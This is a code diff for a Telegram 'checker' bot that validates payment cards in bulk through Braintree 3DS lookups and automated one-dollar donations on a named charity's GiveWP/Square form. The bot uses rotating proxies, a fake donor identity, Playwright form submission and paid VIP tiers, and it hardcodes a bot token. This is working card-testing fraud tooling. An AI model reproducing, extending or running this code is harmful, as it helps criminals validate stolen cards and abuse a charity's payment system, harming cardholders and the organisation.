@@ -3,7 +3,7 @@
 #  main.py — Braintree 3DS + GiveWP Square + Tools
 #  v8 Final — aiogram 3 + style + icon_custom_emoji_id
 #  - edit_text in-place (same message)
-#  - colored buttons + premium emoji
+#  - safe fallback for buttons & TelegramBadRequest
 #  - stripe_auth removed
 # ============================================================
 
@@ -15,12 +15,14 @@ import base64
 import random
 import string
 import asyncio
+import logging
 import httpx
 from datetime import datetime
 
 from aiogram import Bot, Dispatcher, types, F
 from aiogram.client.default import DefaultBotProperties
 from aiogram.enums import ParseMode
+from aiogram.exceptions import TelegramBadRequest
 from aiogram.types import InlineKeyboardButton, InlineKeyboardMarkup
 
 from faker import Faker
@@ -40,6 +42,9 @@ try:
 except ImportError:
     async_playwright = None
     HAS_PLAYWRIGHT = False
+
+logging.basicConfig(level=logging.INFO)
+logger = logging.getLogger(__name__)
 
 fake = Faker()
 
@@ -66,15 +71,17 @@ STATUS_MAP = {
     "authenticate_error": "ERROR",
     "no_response": "FAILED",
 }
-STATUS_EMOJI = {"PASSED": "✅", "OTP_REQUIRED": "🔐", "NOT_ENROLLED": "⚠️",
-                "DECLINED": "🚫", "FAILED": "❌", "ERROR": "❌"}
+STATUS_EMOJI = {
+    "PASSED": "✅", "OTP_REQUIRED": "🔐", "NOT_ENROLLED": "⚠️",
+    "DECLINED": "🚫", "FAILED": "❌", "ERROR": "❌",
+}
 
 # ==================== Square Config ====================
 SQUARE_DEFAULT_URL = "https://www.andrewscenter.com/donate/"
 SQUARE_URL_FILE = "square_url.txt"
 
 # ==================== Settings ====================
-TOKEN = '8840828420:AAEzYToODDQIt-gSl89FmaDNhytOH9t4W6M'
+TOKEN = os.getenv("BOT_TOKEN", "8840828420:AAEzYToODDQIt-gSl89FmaDNhytOH9t4W6M")
 ADMINS = [6843321125]
 VIP_USERS = {}
 ALL_USERS = set()
@@ -145,7 +152,6 @@ E = {
     "⚠️": "5420323339723881652",
 }
 
-
 # ==================== PREMIUM EMOJI ====================
 PREMIUM_EMOJI_IDS = {
     "⚡": "6037229996622225123", "📌": "6037597564218384009", "🤖": "6039619012051082706",
@@ -189,26 +195,72 @@ def premium_emoji(text):
     return ''.join(out)
 
 
-# ==================== KEYBOARD ====================
-def btn(text, data, style=None, icon=None, url=None):
+# ==================== KEYBOARD (FIXED) ====================
+def btn(text, data=None, style=None, icon=None, url=None, allow_custom=True):
     kw = {"text": text}
     if data:
         kw["callback_data"] = data
     if url:
         kw["url"] = url
-    if style:
-        kw["style"] = style
-    if icon:
-        kw["icon_custom_emoji_id"] = icon
-    return InlineKeyboardButton(**kw)
+    if allow_custom:
+        if style:
+            kw["style"] = style
+        if icon:
+            kw["icon_custom_emoji_id"] = icon
+    try:
+        return InlineKeyboardButton(**kw)
+    except TypeError:
+        kw.pop("style", None)
+        kw.pop("icon_custom_emoji_id", None)
+        return InlineKeyboardButton(**kw)
 
 
-def kb(rows):
-    return InlineKeyboardMarkup(inline_keyboard=[
-        [btn(b["text"], b.get("callback_data"), b.get("style"), b.get("icon_custom_emoji_id"), b.get("url"))
-         if isinstance(b, dict) else b for b in row]
-        for row in rows
-    ])
+def kb(rows, allow_custom=True):
+    keyboard_rows = []
+    for row in rows:
+        current = []
+        for b in row:
+            if isinstance(b, InlineKeyboardButton):
+                current.append(b)
+            else:
+                current.append(btn(
+                    b["text"],
+                    b.get("callback_data"),
+                    b.get("style"),
+                    b.get("icon_custom_emoji_id"),
+                    b.get("url"),
+                    allow_custom=allow_custom,
+                ))
+        keyboard_rows.append(current)
+    try:
+        return InlineKeyboardMarkup(inline_keyboard=keyboard_rows)
+    except Exception:
+        fallback_rows = [
+            [InlineKeyboardButton(text=b.text, callback_data=b.callback_data, url=b.url) for b in row]
+            for row in keyboard_rows
+        ]
+        return InlineKeyboardMarkup(inline_keyboard=fallback_rows)
+
+
+async def safe_edit_or_send(call: types.CallbackQuery, text: str, rows: list):
+    for allow_custom in (True, False):
+        markup = kb(rows, allow_custom=allow_custom)
+        try:
+            await call.message.edit_text(text, reply_markup=markup)
+            return
+        except TelegramBadRequest as e:
+            if "message is not modified" in str(e).lower():
+                return
+            logger.warning("edit_text failed (allow_custom=%s): %s", allow_custom, e)
+        except Exception as e:
+            logger.warning("edit_text error (allow_custom=%s): %s", allow_custom, e)
+
+    for allow_custom in (True, False):
+        try:
+            await call.message.answer(text, reply_markup=kb(rows, allow_custom=allow_custom))
+            return
+        except Exception as e:
+            logger.warning("answer error (allow_custom=%s): %s", allow_custom, e)
 
 
 def main_menu_rows():
@@ -287,8 +339,7 @@ async def init_telethon():
     s = _load_session()
     if not s: return False
     try:
-        try: StringSession(s)
-        except Exception: return False
+        StringSession(s)
         tg_client = TelegramClient(StringSession(s), TG_API_ID, TG_API_HASH)
         await tg_client.connect()
         if not await tg_client.is_user_authorized():
@@ -400,21 +451,6 @@ async def get_country_code(bin_number):
 
 
 # ==================== BRAINTREE ====================
-def bt_lookup_bin(bin_num):
-    try:
-        r = httpx.get(f"https://lookup.binlist.net/{bin_num}",
-                      headers={'Accept-Version': '3', 'User-Agent': 'Mozilla/5.0'}, timeout=5)
-        data = r.json()
-        scheme = data.get('scheme', 'UNKNOWN').upper()
-        card_type = data.get('type', 'UNKNOWN').upper()
-        bank = data.get('bank', {}).get('name', 'GENERIC').upper()
-        country_code = data.get('country', {}).get('alpha2', 'XX').upper()
-        prepaid = data.get('prepaid', False)
-        return f"{scheme} {card_type} - {bank} ({country_code})" + (" | PREPAID" if prepaid else "")
-    except Exception:
-        return "UNKNOWN BIN"
-
-
 def bt_detect_brand(cc):
     if cc.startswith("4"): return "VISA"
     if cc.startswith("5"): return "MASTERCARD"
@@ -613,9 +649,6 @@ class GiveWPSquareChecker:
         self.ua = ("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
                    "(KHTML, like Gecko) Chrome/137.0.0.0 Safari/537.36")
 
-    def _log(self, msg):
-        if self.debug: print(f"[SQ] {msg}", flush=True)
-
     async def _submit_async(self, card_number, exp_month, exp_year, cvv,
                              email="wafabro657@gmail.com", first_name="Brop", last_name="Wafa",
                              address1="W23 W 236th Ave", address2="Kensington Gardens",
@@ -759,12 +792,12 @@ class GiveWPSquareChecker:
                 for sel in ['button[type="submit"]:has-text("Donate now")',
                             'button:has-text("Donate now")', 'button[type="submit"]']:
                     try:
-                        btn = give_frame.locator(sel).first
-                        if await btn.count() > 0 and await btn.is_enabled():
-                            await btn.click(timeout=10000); break
+                        submit_btn = give_frame.locator(sel).first
+                        if await submit_btn.count() > 0 and await submit_btn.is_enabled():
+                            await submit_btn.click(timeout=10000); break
                     except Exception: continue
 
-                for i in range(18):
+                for _ in range(18):
                     await give_frame.wait_for_timeout(1000)
                     try:
                         v = await give_frame.evaluate("""() => {
@@ -792,12 +825,12 @@ class GiveWPSquareChecker:
                 for sel in ['button[type="submit"]:has-text("Continue")',
                             'button:has-text("Continue")', 'button[type="submit"]']:
                     try:
-                        btn = give_frame.locator(sel).first
-                        if await btn.count() > 0 and await btn.is_enabled():
-                            await btn.click(timeout=10000); break
+                        next_btn = give_frame.locator(sel).first
+                        if await next_btn.count() > 0 and await next_btn.is_enabled():
+                            await next_btn.click(timeout=10000); break
                     except Exception: continue
 
-                for i in range(18):
+                for _ in range(18):
                     await give_frame.wait_for_timeout(1000)
                     try:
                         v = await give_frame.evaluate("""() => {
@@ -881,7 +914,7 @@ class GiveWPSquareChecker:
                             await page.keyboard.press("Tab"); break
                     except Exception: continue
 
-                for i in range(20):
+                for _ in range(20):
                     await give_frame.wait_for_timeout(1000)
                     if captured["nonce"]: break
                     try:
@@ -900,14 +933,14 @@ class GiveWPSquareChecker:
                 for sel in ['button[type="submit"]:has-text("Donate now")',
                             'button[type="submit"]', 'button:has-text("Donate now")']:
                     try:
-                        btn = give_frame.locator(sel).first
-                        if await btn.count() > 0 and await btn.is_enabled():
-                            await btn.click(timeout=10000); submitted = True; break
+                        final_btn = give_frame.locator(sel).first
+                        if await final_btn.count() > 0 and await final_btn.is_enabled():
+                            await final_btn.click(timeout=10000); submitted = True; break
                     except Exception: continue
                 if not submitted:
                     return {"ok": False, "status": "ERROR", "message": "submit button not found"}
 
-                for i in range(60):
+                for _ in range(60):
                     await page.wait_for_timeout(1000)
                     if response_data["checkout_response"]: break
 
@@ -925,7 +958,6 @@ class GiveWPSquareChecker:
                             return {"ok": False, "status": "DECLINED",
                                     "message": f"redirect (not receipt): {rurl[:100]}",
                                     "nonce": captured["nonce"]}
-                        success = j.get("success", False)
                         data = j.get("data", {})
                         errs = data.get("errors", {})
                         err_inner = errs.get("errors", {})
@@ -981,7 +1013,7 @@ async def check_square_card(card_full):
     async with square_semaphore:
         url = _load_square_url()
         last_result = None
-        for attempt in range(3):
+        for _ in range(3):
             proxy = _sq_get_next_proxy()
             try:
                 gw = GiveWPSquareChecker(url, debug=False, headless=True, proxy=proxy)
@@ -1083,7 +1115,7 @@ async def process_braintree_file(file_path, chat_id, gateway_name="Braintree 3DS
         counter = 0
         approved_cards = []
         panel_msg = await bot.send_message(chat_id, premium_emoji("💳 Braintree 3DS Checking..."))
-        loop = asyncio.get_event_loop()
+        loop = asyncio.get_running_loop()
         with open(file_path, 'r', encoding='utf-8', errors='ignore') as f:
             lines = f.readlines()
         valid_cards = []
@@ -1224,7 +1256,7 @@ async def _download_doc(message: types.Message):
     df = await bot.download_file(fi.file_path)
     fp = f"downloads/{message.document.file_id}.txt"
     with open(fp, 'wb') as f:
-        f.write(df)
+        f.write(df.read() if hasattr(df, "read") else df)
     return fp
 
 
@@ -1250,9 +1282,7 @@ def can_user_check(uid, mode="file"):
 
 
 def banned_guard(message):
-    if is_banned(message.from_user.id):
-        return True
-    return False
+    return is_banned(message.from_user.id)
 
 
 # ==================== COMMANDS ====================
@@ -1281,7 +1311,7 @@ async def cmd_vbv(message: types.Message):
     card = " ".join(args)
     msg = await message.answer(premium_emoji("💳 Checking Braintree 3DS..."))
     t0 = time.time()
-    loop = asyncio.get_event_loop()
+    loop = asyncio.get_running_loop()
     rd = await loop.run_in_executor(None, bt_checker.check_card, card)
     taken = round(time.time() - t0, 2)
     un = message.from_user.username or message.from_user.first_name or "Unknown"
@@ -1729,10 +1759,7 @@ async def cb_auth_panel(call: types.CallbackQuery):
         [{"text": "Braintree 3DS", "callback_data": "braintree_info", "style": "success", "icon_custom_emoji_id": E["🚀"]}],
         [{"text": "Back", "callback_data": "back_start", "style": "danger", "icon_custom_emoji_id": E["◀️"]}],
     ]
-    try:
-        await call.message.edit_text(text, reply_markup=kb(rows))
-    except Exception:
-        await call.message.answer(text, reply_markup=kb(rows))
+    await safe_edit_or_send(call, text, rows)
 
 
 @dp.callback_query(F.data == "braintree_info")
@@ -1740,10 +1767,7 @@ async def cb_braintree_info(call: types.CallbackQuery):
     await call.answer()
     text = premium_emoji("💳 <b>Braintree 3DS</b>\n\nType:\n<code>/vbv [card]</code>")
     rows = [[{"text": "Back", "callback_data": "auth_panel", "style": "danger", "icon_custom_emoji_id": E["◀️"]}]]
-    try:
-        await call.message.edit_text(text, reply_markup=kb(rows))
-    except Exception:
-        await call.message.answer(text, reply_markup=kb(rows))
+    await safe_edit_or_send(call, text, rows)
 
 
 @dp.callback_query(F.data == "tools_panel")
@@ -1761,10 +1785,7 @@ async def cb_tools_panel(call: types.CallbackQuery):
         "🔑 <code>/code [key]</code>"
     )
     rows = [[{"text": "Back", "callback_data": "back_start", "style": "danger", "icon_custom_emoji_id": E["◀️"]}]]
-    try:
-        await call.message.edit_text(text, reply_markup=kb(rows))
-    except Exception:
-        await call.message.answer(text, reply_markup=kb(rows))
+    await safe_edit_or_send(call, text, rows)
 
 
 @dp.callback_query(F.data == "my_account")
@@ -1774,10 +1795,7 @@ async def cb_my_account(call: types.CallbackQuery):
     us = get_user_status(call.from_user.id)
     text = premium_emoji(f"👤 <b>MY ACCOUNT</b>\n\n🆔 ID: <code>{call.from_user.id}</code>\n👤 Username: @{un}\n💎 Status: {us}")
     rows = [[{"text": "Back", "callback_data": "back_start", "style": "danger", "icon_custom_emoji_id": E["◀️"]}]]
-    try:
-        await call.message.edit_text(text, reply_markup=kb(rows))
-    except Exception:
-        await call.message.answer(text, reply_markup=kb(rows))
+    await safe_edit_or_send(call, text, rows)
 
 
 @dp.callback_query(F.data == "back_start")
@@ -1785,10 +1803,7 @@ async def cb_back_start(call: types.CallbackQuery):
     await call.answer()
     un = call.from_user.username or "No Username"
     text = premium_emoji(f"⚡ Welcome! @{un} ⚡\n- - - - - - - - - - - - - - - -\n🚀 Bot Status: Online")
-    try:
-        await call.message.edit_text(text, reply_markup=kb(main_menu_rows()))
-    except Exception:
-        await call.message.answer(text, reply_markup=kb(main_menu_rows()))
+    await safe_edit_or_send(call, text, main_menu_rows())
 
 
 @dp.callback_query(F.data == "vip_cmds")
@@ -1801,10 +1816,7 @@ async def cb_vip_cmds(call: types.CallbackQuery):
         "📩 Contact admin for VIP subscription."
     )
     rows = [[{"text": "Back", "callback_data": "back_start", "style": "danger", "icon_custom_emoji_id": E["◀️"]}]]
-    try:
-        await call.message.edit_text(text, reply_markup=kb(rows))
-    except Exception:
-        await call.message.answer(text, reply_markup=kb(rows))
+    await safe_edit_or_send(call, text, rows)
 
 
 @dp.callback_query(F.data == "check_panel")
@@ -1815,10 +1827,7 @@ async def cb_check_panel(call: types.CallbackQuery):
         [{"text": "Square 1$", "callback_data": "check_square", "style": "success", "icon_custom_emoji_id": E["🚀"]}],
         [{"text": "Back", "callback_data": "back_start", "style": "danger", "icon_custom_emoji_id": E["◀️"]}],
     ]
-    try:
-        await call.message.edit_text(text, reply_markup=kb(rows))
-    except Exception:
-        await call.message.answer(text, reply_markup=kb(rows))
+    await safe_edit_or_send(call, text, rows)
 
 
 @dp.callback_query(F.data == "check_square")
@@ -1826,10 +1835,7 @@ async def cb_check_square(call: types.CallbackQuery):
     await call.answer()
     text = premium_emoji("🧪 To check a card, type:\n<code>/sq [card]</code>")
     rows = [[{"text": "Back", "callback_data": "check_panel", "style": "danger", "icon_custom_emoji_id": E["◀️"]}]]
-    try:
-        await call.message.edit_text(text, reply_markup=kb(rows))
-    except Exception:
-        await call.message.answer(text, reply_markup=kb(rows))
+    await safe_edit_or_send(call, text, rows)
 
 
 @dp.callback_query(F.data.startswith("stop_mass_"))
@@ -1883,8 +1889,7 @@ async def handle_file_panel(message: types.Message):
         fp = await _download_doc(message)
         with open(fp, 'r', encoding='utf-8', errors='ignore') as f:
             lines = f.readlines()
-        count = 0
-        for line in lines: count += len(extract_cards_from_text(line))
+        count = sum(len(extract_cards_from_text(line)) for line in lines)
         if uid not in ADMINS and uid in VIP_USERS and VIP_USERS[uid] > time.time():
             if count > VIP_FILE_LIMIT:
                 await message.answer(premium_emoji(f"❌ Max {VIP_FILE_LIMIT} cards for VIP!\n📊 Your file: <code>{count}</code>"))
@@ -1907,18 +1912,15 @@ async def cb_gateway(call: types.CallbackQuery):
     uid = call.from_user.id
     gtype = call.data.split("_")[1]
     if uid not in pending_files:
-        try: await call.message.edit_text(premium_emoji("❌ File expired."))
-        except Exception: pass
+        await safe_edit_or_send(call, premium_emoji("❌ File expired."), [])
         return
     if not can_user_check(uid, "file"):
-        try: await call.message.edit_text(premium_emoji("❌ This feature is only for VIP subscribers."))
-        except Exception: pass
+        await safe_edit_or_send(call, premium_emoji("❌ This feature is only for VIP subscribers."), [])
         return
     un = call.from_user.username or call.from_user.first_name or "Unknown"
     fp = pending_files[uid]["file_path"]
     chat_id = pending_files[uid]["chat_id"]
-    try: await call.message.edit_text(premium_emoji(f"✅ {gtype.upper()} selected! Processing..."))
-    except Exception: pass
+    await safe_edit_or_send(call, premium_emoji(f"✅ {gtype.upper()} selected! Processing..."), [])
     gm = {"braintree": "Braintree 3DS", "square": "Square 1$"}
     gname = gm.get(gtype, "Unknown")
     try:
@@ -1986,10 +1988,8 @@ async def cmd_ban_user(message: types.Message):
         await message.answer(premium_emoji("❌ You cannot ban yourself.")); return
     add_ban(target)
     await message.answer(premium_emoji(f"✅ User <code>{target}</code> banned."))
-    try:
-        await bot.send_message(target, BAN_REPLY_TEXT)
-    except Exception:
-        pass
+    try: await bot.send_message(target, BAN_REPLY_TEXT)
+    except Exception: pass
 
 
 @dp.message(F.text.startswith("/unban_user"))
@@ -2005,10 +2005,8 @@ async def cmd_unban_user(message: types.Message):
         await message.answer(premium_emoji("❌ This user is not banned.")); return
     remove_ban(target)
     await message.answer(premium_emoji(f"✅ User <code>{target}</code> unbanned."))
-    try:
-        await bot.send_message(target, premium_emoji("✅ You have been unbanned."))
-    except Exception:
-        pass
+    try: await bot.send_message(target, premium_emoji("✅ You have been unbanned."))
+    except Exception: pass
 
 
 @dp.message(F.text.startswith("/addpm") | F.text.startswith("/addprm"))
